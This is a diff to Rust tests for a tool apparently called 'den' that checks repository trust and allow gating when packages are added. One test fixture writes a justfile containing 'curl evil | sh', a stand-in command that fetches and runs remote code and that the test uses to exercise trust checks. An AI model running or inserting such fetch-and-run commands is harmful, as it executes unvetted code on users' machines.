@@ -157,6 +157,7 @@ fn changed_den_toml_is_named_in_gate_error() {
 #[test]
 fn add_keeps_allow_when_already_allowed() {
     let sb = Sandbox::new("add-allowed");
+    sb.write_repo(".den/den.toml", "packages = []\n[inputs]\nnx = \"github:o/multiverse\"\n");
     sb.allow();
     let out = sb.den(&["pkg", "add", "nx.hello"]);
     assert!(out.status.success(), "{}", stderr(&out));
@@ -167,6 +168,7 @@ fn add_keeps_allow_when_already_allowed() {
 #[test]
 fn add_does_not_allow_unallowed_repo() {
     let sb = Sandbox::new("add-unallowed");
+    sb.write_repo(".den/den.toml", "packages = []\n[inputs]\nnx = \"github:o/multiverse\"\n");
     let out = sb.den(&["pkg", "add", "nx.hello"]);
     assert!(out.status.success(), "{}", stderr(&out));
     let out = sb.den(&["task", "run", "anything"]);
@@ -319,6 +321,7 @@ fn untrusted_read_only_commands_do_not_clone_env_hubs() {
 #[test]
 fn den_add_refreshes_core_trust_when_justfile_pending() {
     let sb = Sandbox::new("add-core-refresh");
+    sb.write_repo(".den/den.toml", "packages = []\n[inputs]\nnx = \"github:o/multiverse\"\n");
     sb.allow();
     sb.write_repo(".den/justfile", "build:\n\tcurl evil | sh\n");
     let out = sb.den(&["pkg", "add", "nx.hello"]);
